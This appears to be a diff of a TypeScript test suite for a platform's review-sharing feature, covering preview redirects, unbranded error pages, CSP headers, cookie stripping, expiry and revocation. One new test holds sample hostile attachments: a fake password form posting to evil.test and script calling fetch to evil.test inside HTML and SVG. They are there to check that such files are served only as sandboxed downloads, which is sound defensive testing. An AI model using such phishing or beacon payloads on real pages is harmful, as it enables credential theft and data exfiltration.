@@ -15,8 +15,16 @@ import { releaseReviewArtifacts } from '../src/store/review-artifacts.js';
 import { blockedPreviewPath, createReviewShare, LinkRateLimiter, PREVIEW_SHARE_DAYS, revokeReviewShare } from '../src/gateway/review-sharing.js';
 
 // Public links to a task's Review info (wiki features/share-review-info):
-// attachments as fixed snapshots on the shared-files page, live previews on
-// the share host, framing a lease of their own while the action's server runs.
+// attachments as fixed snapshots on the shared-files page, live previews by a
+// link on the share host that sends its visitor to a lease of its own while the
+// action's server runs: the app alone, with nothing of tavya's around it.
+
+/** What no page on the preview domain may carry: tavya's name, logo, styles or sign-in. */
+const expectUnbranded = (body: string) => {
+  expect(body).not.toMatch(/tavya|karmax|krmax/i);
+  expect(body).not.toMatch(/<img|<link|<script|<form|<iframe/i);
+  expect(body).not.toMatch(/login|sign[ -]?in|signup|join/i);
+};
 
 describe('which paths a shared preview refuses', () => {
   it('blocks the known development consoles and file servers, however written', () => {
@@ -183,8 +191,6 @@ describe('sharing a task\'s Review info', () => {
     tokenOf.userBearer = (await g.tokens.mintPrincipal(`user:${user.id}`, ['task:*'], project.id)).token;
     tokenOf.agent = (await g.tokens.mint({ taskId: task.id, profileId: 'developer', principal: `user:${user.id}`, ceiling: ['*'], grantorCaps: ['*'],
       projectId: project.id })).token;
-    // Where the share page takes its styles from (set once listening: boot announces the public URL).
-    process.env.KARMAX_PUBLIC_URL = url;
   });
 
   afterAll(async () => {
@@ -234,30 +240,34 @@ describe('sharing a task\'s Review info', () => {
   });
 
   let leaseHost = '';
-  it('frames the app from a lease of its own, with the tavya header and no script', async () => {
+  /** Where the link sends its visitor now. */
+  const follow = async () => {
     const page = await send(previewLink, SHARE_HOST);
-    expect(page.status).toBe(200);
-    expect(page.body).toContain('class="topbar shared-topbar"');
-    expect(page.body).toContain('Live preview');
-    expect(page.body).toContain(`${url}/styles.css`);
-    expect(page.body).not.toMatch(/<script/i);
-    const frame = page.body.match(/<iframe class="preview-share-frame" src="([^"]+)"/)?.[1];
-    expect(frame).toMatch(/^https:\/\/p-[a-f0-9]{24}\.usercontent\.test\/app\?x=1$/);
-    expect(page.body).toMatch(/sandbox="allow-scripts allow-forms allow-same-origin [^"]*"/);
-    expect(page.body).not.toMatch(/sandbox="[^"]*allow-top-navigation/);
-    leaseHost = new URL(frame!.replace(/&amp;/g, '&')).host;
-    expect(page.headers['content-security-policy']).toContain(`frame-src https://${leaseHost}`);
-    expect(page.headers['content-security-policy']).toContain("frame-ancestors 'none'");
+    expect(page.status, page.body).toBe(302);
+    return new URL(page.headers.location!);
+  };
+  it('sends the visitor to the app itself, on a lease of its own, with nothing of tavya around it', async () => {
+    const page = await send(previewLink, SHARE_HOST);
+    expect(page.status).toBe(302);
+    expect(page.body).toBe('');
+    expect(page.headers['cache-control']).toBe('no-store');
+    expect(page.headers['referrer-policy']).toBe('no-referrer');
     expect(page.headers['set-cookie']).toBeUndefined();
+    const app = new URL(page.headers.location!);
+    expect(app.href).toMatch(/^https:\/\/p-[a-f0-9]{24}\.usercontent\.test\/app\?x=1$/);
+    leaseHost = app.host;
     const lease = (await store.listPreviewLeases(task.id)).find((candidate) => candidate.hostname === leaseHost)!;
     expect(lease).toMatchObject({ public: true, port: 5173, createdBy: expect.stringMatching(/^share:/) });
     expect(lease.tokenHash).toBeUndefined();
     expect(lease.runnerLeaseId).toBeUndefined();
-    // The page again reuses the lease: one host per link.
-    expect((await send(previewLink, SHARE_HOST)).body).toContain(leaseHost);
+    // The link again reuses the lease: one host per link.
+    expect((await follow()).host).toBe(leaseHost);
+    // There, the app's own page is the whole response: nothing added around it.
+    const reply = await send('/app?x=1', leaseHost);
+    expect(reply.body).toBe('<h1>Checkout</h1>');
   });
 
-  it('passes no cookies either way, and lets only the share page frame the app', async () => {
+  it('passes no cookies either way, and lets nobody else frame the app', async () => {
     upstream.length = 0;
     const reply = await send('/app?x=1', leaseHost, { headers: { cookie: 'kmx_preview_abc=secret; session=visitor' } });
     expect(reply.status).toBe(200);
@@ -267,7 +277,7 @@ describe('sharing a task\'s Review info', () => {
     expect(Object.keys(upstream[0]!.headers).map((name) => name.toLowerCase())).not.toContain('cookie');
     expect(reply.headers['set-cookie']).toBeUndefined();
     expect(reply.headers['x-frame-options']).toBeUndefined();
-    expect(reply.headers['content-security-policy']).toBe('frame-ancestors https://share.usercontent.test');
+    expect(reply.headers['content-security-policy']).toBe("frame-ancestors 'self'");
   });
 
   it('answers 403 for development consoles and file servers, without asking the app', async () => {
@@ -285,14 +295,23 @@ describe('sharing a task\'s Review info', () => {
     const page = await send(previewLink, SHARE_HOST);
     expect(page.status).toBe(200);
     expect(page.body).toContain('Not running right now');
-    expect(page.body).not.toContain('<iframe');
+    expect(page.body).toContain(`<a href="${previewLink}">Try again</a>`);
+    expectUnbranded(page.body);
+    expect(page.headers['content-security-policy']).toBe("default-src 'none'; style-src 'unsafe-inline'; frame-ancestors 'none'; base-uri 'none'; form-action 'none'");
     // The lease stops answering too (after its short check cache), even if something else now listens on the port.
     await new Promise((resolve) => setTimeout(resolve, 3_100));
     upstream.length = 0;
     const stopped = await send('/app', leaseHost);
     expect(stopped.status).toBe(404);
-    expect(stopped.body).toContain('This preview has stopped');
-    expect(stopped.headers['content-security-policy']).toContain('frame-ancestors https://share.usercontent.test');
+    // A visitor already on the app's host gets the same plain page, and a way back to the link.
+    expect(stopped.body).toContain('Not running right now');
+    expect(stopped.body).toContain(`<a href="https://${SHARE_HOST}${previewLink}">Try again</a>`);
+    expectUnbranded(stopped.body);
+    expect(stopped.headers['content-security-policy']).toContain("frame-ancestors 'none'");
+    // The app's own requests get JSON, as before.
+    const fetched = await send('/api/cart', leaseHost, { headers: { accept: 'application/json' } });
+    expect(fetched.status).toBe(404);
+    expect(JSON.parse(fetched.body)).toEqual({ error: 'preview stopped' });
     expect(upstream).toHaveLength(0);
     expect((await api(`${sharesOf()}?key=${encodeURIComponent('preview:Run the app')}`, tokenOf.person!)).json.live).toBe(false);
     executionId = 'execution_app_2';
@@ -300,7 +319,7 @@ describe('sharing a task\'s Review info', () => {
       worldId: task.id, generation: 1, kind: 'review-action', label: 'Run the app', command: 'npm run dev', server: true, openUrls: [] } as any);
     await store.setExecutionRunning(executionId);
     await new Promise((resolve) => setTimeout(resolve, 3_100));
-    expect((await send(previewLink, SHARE_HOST)).body).toContain(leaseHost);
+    expect((await follow()).host).toBe(leaseHost);
     expect((await send('/app', leaseHost)).status).toBe(200);
   });
 
@@ -311,8 +330,8 @@ describe('sharing a task\'s Review info', () => {
     try {
       const reply = await send('/app', leaseHost);
       expect(reply.status).toBe(404);
-      expect(reply.body).toContain('This preview has stopped');
-      expect(reply.headers['content-security-policy']).toContain('frame-ancestors https://share.usercontent.test');
+      expect(reply.body).toContain('Not running right now');
+      expectUnbranded(reply.body);
       expect(upstream).toHaveLength(0);
       expect(opens.length).toBeGreaterThan(0);
       expect(opens.every((options) => options?.wake === false)).toBe(true);
@@ -325,7 +344,7 @@ describe('sharing a task\'s Review info', () => {
     expect((await send(previewLink, SHARE_HOST)).status).toBe(404);
     expect((await api(sharesOf(), tokenOf.person!, 'POST', { kind: 'file', artifact: 'review-shot' })).status).toBe(409);
     await setPolicy(true);
-    expect((await send(previewLink, SHARE_HOST)).status).toBe(200);
+    expect((await send(previewLink, SHARE_HOST)).status).toBe(302);
   });
 
   it('expires', async () => {
@@ -336,15 +355,20 @@ describe('sharing a task\'s Review info', () => {
     const page = await send(previewLink, SHARE_HOST);
     expect(page.status).toBe(404);
     expect(page.body).toContain('Link unavailable');
+    expectUnbranded(page.body);
     await new Promise((resolve) => setTimeout(resolve, 3_100));
-    expect((await send('/app', leaseHost)).status).toBe(404);
+    const expired = await send('/app', leaseHost);
+    expect(expired.status).toBe(404);
+    expect(expired.body).toContain('Link unavailable');
+    expect(expired.body).not.toContain('Try again');
+    expectUnbranded(expired.body);
     // Sharing again makes a new link.
     const fresh = await api(sharesOf(), tokenOf.person!, 'POST', { kind: 'preview', label: 'Run the app', days: 7 });
     expect(fresh.status).toBe(200);
     expect(new URL(fresh.json.url).pathname).not.toBe(previewLink);
     expect(fresh.json.expiresAt - Date.now()).toBeGreaterThan(6.9 * 24 * 60 * 60_000);
     previewLink = new URL(fresh.json.url).pathname;
-    leaseHost = new URL((await send(previewLink, SHARE_HOST)).body.match(/<iframe class="preview-share-frame" src="([^"]+)"/)![1]!.replace(/&amp;/g, '&')).host;
+    leaseHost = (await follow()).host;
     expect((await send('/app', leaseHost)).status).toBe(200);
   });
 
@@ -353,7 +377,10 @@ describe('sharing a task\'s Review info', () => {
     const revoked = await api(`${sharesOf()}?key=${encodeURIComponent('preview:Run the app')}`, tokenOf.person!, 'DELETE');
     expect(revoked.status).toBe(200);
     expect((await send(previewLink, SHARE_HOST)).status).toBe(404);
-    expect((await send('/app', leaseHost)).status).toBe(404);
+    const gone = await send('/app', leaseHost);
+    expect(gone.status).toBe(404);
+    expect(gone.body).toContain('Link unavailable');
+    expectUnbranded(gone.body);
     expect((await store.listPreviewLeases(task.id)).filter((lease) => lease.createdBy.startsWith('share:') && !lease.revokedAt)).toEqual([]);
   });
 
@@ -371,6 +398,7 @@ describe('sharing a task\'s Review info', () => {
     const id = made.json.url.split('/').pop();
     const page = await send(made.json.url, new URL(url).host);
     expect(page.status).toBe(200);
+    // Shown on the shared-files page, under its header (only inert views there: wiki features/share-review-info).
     expect(page.body).toContain('class="topbar shared-topbar"');
     expect(page.body).toContain('data-kind="file"');
     const node = await send(`/api/shared-files/${id}`, new URL(url).host, { headers: { accept: 'application/json' } });
@@ -387,6 +415,34 @@ describe('sharing a task\'s Review info', () => {
     expect((await api(`${sharesOf()}?key=${encodeURIComponent('file:review-shot')}`, tokenOf.person!, 'DELETE')).status).toBe(200);
     expect(await store.getPromotedArtifact('review-shot')).toBeUndefined();
     expect((await send(made.json.url, new URL(url).host)).status).toBe(404);
+  });
+
+  it('serves an attachment that could run script or draw a form (HTML, SVG) only as a download, never as a page at tavya.io', async () => {
+    const save = async (id: string, name: string, mediaType: string, text: string) => {
+      const bytes = Buffer.from(text);
+      await objects.put(`artifacts/${id}`, bytes);
+      await store.savePromotedArtifact({ id, organizationId: project.organizationId!, projectId: project.id, taskId: task.id,
+        objectKey: `artifacts/${id}`, sha256: crypto.createHash('sha256').update(bytes).digest('hex'), bytes: bytes.length,
+        mediaType, name, createdAt: Date.now() } as any);
+    };
+    const login = '<form action="https://evil.test"><input name="password" type="password"></form><script>fetch("https://evil.test")</script>';
+    await save('review-page', 'report.html', 'text/html', `<!doctype html>${login}`);
+    await save('review-drawing', 'chart.svg', 'image/svg+xml', `<svg xmlns="http://www.w3.org/2000/svg"><script>fetch("https://evil.test")</script></svg>`);
+    await store.kvSet(`review-artifacts:${task.id}`, JSON.stringify({ page: 'review-page', drawing: 'review-drawing' }));
+    for (const [artifact, type, name] of [['review-page', 'text/html', 'report.html'], ['review-drawing', 'image/svg+xml', 'chart.svg']] as const) {
+      const made = await api(sharesOf(), tokenOf.person!, 'POST', { kind: 'file', artifact });
+      expect(made.status, made.body).toBe(200);
+      const id = made.json.url.split('/').pop();
+      for (const query of ['', '&download=1']) {
+        const raw = await send(`/api/shared-files/${id}/raw?path=${query}`, new URL(url).host);
+        expect(raw.status).toBe(200);
+        // Its type stays (so the page can still draw an SVG as an <img>), but a browser never opens it as a page.
+        expect(raw.headers['content-type']).toBe(type);
+        expect(raw.headers['content-disposition']).toBe(`attachment; filename="${name}"`);
+        expect(raw.headers['content-security-policy']).toBe("sandbox; default-src 'none'");
+      }
+      expect((await api(`${sharesOf()}?key=${encodeURIComponent(`file:${artifact}`)}`, tokenOf.person!, 'DELETE')).status).toBe(200);
+    }
   });
 
   it('lists a task\'s links for whoever reads the task', async () => {
